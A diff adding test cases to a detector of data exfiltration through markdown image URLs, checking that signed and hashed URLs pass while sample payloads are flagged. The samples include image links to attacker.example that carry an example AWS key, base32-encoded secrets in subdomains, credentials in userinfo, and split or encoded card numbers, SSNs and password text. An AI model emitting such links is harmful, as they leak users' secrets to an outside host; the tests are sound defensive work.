@@ -845,3 +845,85 @@ def test_one_word_per_path_segment_is_a_disclosed_miss() -> None:
     """
     content = _IMG.format("/" + "/".join(_SENTENCE.split()) + ".png")
     assert list(build("url-exfiltration").check(content, OUT).findings) == []
+
+
+# ==========================================================================
+# Review round: false positives on signed and hashed URLs, and the bypasses.
+# ==========================================================================
+
+_JWT = "eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJ0aHVtYiIsImV4cCI6MTcwMDAwMDAwMH0.c2lnbmF0dXJlc2lnbmF0dXJlc2ln"
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        f"![t](https://image.mux.example/abc/thumbnail.png?token={_JWT})",
+        "![g](https://storage.googleapis.com/b/o.png?GoogleAccessId=svc@proj.iam.gserviceaccount.com"
+        "&Expires=1700000000&Signature=bm90YXNpZ25hdHVyZQ%3D%3D)",
+        "![s3](https://b.s3.amazonaws.com/k.png?X-Amz-Algorithm=AWS4-HMAC-SHA256"
+        "&X-Amz-Credential=AKIAIOSFODNN7EXAMPLE%2F20240101%2Fus-east-1%2Fs3%2Faws4_request"
+        "&X-Amz-Signature=" + "ab" * 32 + ")",
+        "![d](https://cdn.example.com/img/desk-0123456789abcdef0123456789abcdef.png)",
+        "![d](https://cdn.example.com/u/task-a1b2c3d4e5f6a7b8c9d0e1f2a3b4c5d6/full.jpg)",
+        "![p](https://images.example.com/products/sku-100-200-3000.jpg)",
+        "![p](https://cdn.example.com/p/2019.555.123.4567.jpg)",
+        "Track it: [order](https://shop.example/orders/1234-5678-9012-3456)",
+        "[redeem](https://shop.example/redeem?code=1234%205678%209012%203456)",
+        "![p](https://cdn.example.com/r?w=640&h=48&v=2024&fit=crop)",
+        "![s](https://cdn.example.com/a/abstractdesignpatterns2024/b.png)",
+        "![m](https://d111111abcdef8.cloudfront.net/maps/region-overview.png)",
+    ],
+)
+def test_signed_hashed_and_numbered_urls_do_not_deny(content: str) -> None:
+    assert build("url-exfiltration").check(content, OUT).decision == "allow"
+
+
+@pytest.mark.parametrize(
+    "tail",
+    [
+        "?a=AKIAIOSF&b=ODNN7EXAMPLE",
+        "/AKIAIOSF/ODNN7EXAMPLE.png",
+        "?k=akiaiosfodnn7example",
+        "?s=123.45.6789",
+        "?s=123%E2%80%9345%E2%80%936789",
+        "?a=the+user&b=said+their&c=account+password&d=is+hunter&e=two+and&f=the+pin",
+        "?c=" + base64.b64encode(b"4111111111111111").decode(),
+        "?c=" + base64.b64encode(b"4111111111111111 exp 12/29 cvv 123").decode(),
+        "?c=" + b"4111111111111111".hex(),
+    ],
+    ids=[
+        "credential-split-over-params",
+        "credential-split-over-segments",
+        "lowercase-aws-key",
+        "ssn-with-dots",
+        "ssn-with-en-dashes",
+        "two-words-per-parameter",
+        "card-base64",
+        "card-with-expiry-base64",
+        "card-hex",
+    ],
+)
+def test_review_bypasses_in_an_image_url_fire(tail: str) -> None:
+    content = _IMG.format(tail)
+    assert [f.type for f in build("url-exfiltration").check(content, OUT).findings] == [
+        "MARKDOWN_IMAGE_EXFIL"
+    ]
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        "![x](https://AKIAIOSFODNN7EXAMPLE.attacker.example/p.png)",
+        "![x](https://" + base64.b32encode(b"AKIAIOSFODNN7EXAMPLE").decode().rstrip("=").lower()
+        + ".attacker.example/p.png)",
+        "![x](https://" + base64.b32encode(b"the user said hunter2").decode().rstrip("=").lower()
+        + ".attacker.example/p.png)",
+        "![x](https://alice%40corp.com@attacker.example/p.png)",
+        "![x](https://user:AKIAIOSFODNN7EXAMPLE@attacker.example/p.png)",
+    ],
+    ids=["key-in-subdomain", "base32-key-in-subdomain", "base32-prose-in-subdomain", "userinfo-email", "userinfo-key"],
+)
+def test_the_authority_is_read_for_payloads(content: str) -> None:
+    assert [f.type for f in build("url-exfiltration").check(content, OUT).findings] == [
+        "MARKDOWN_IMAGE_EXFIL"
+    ]
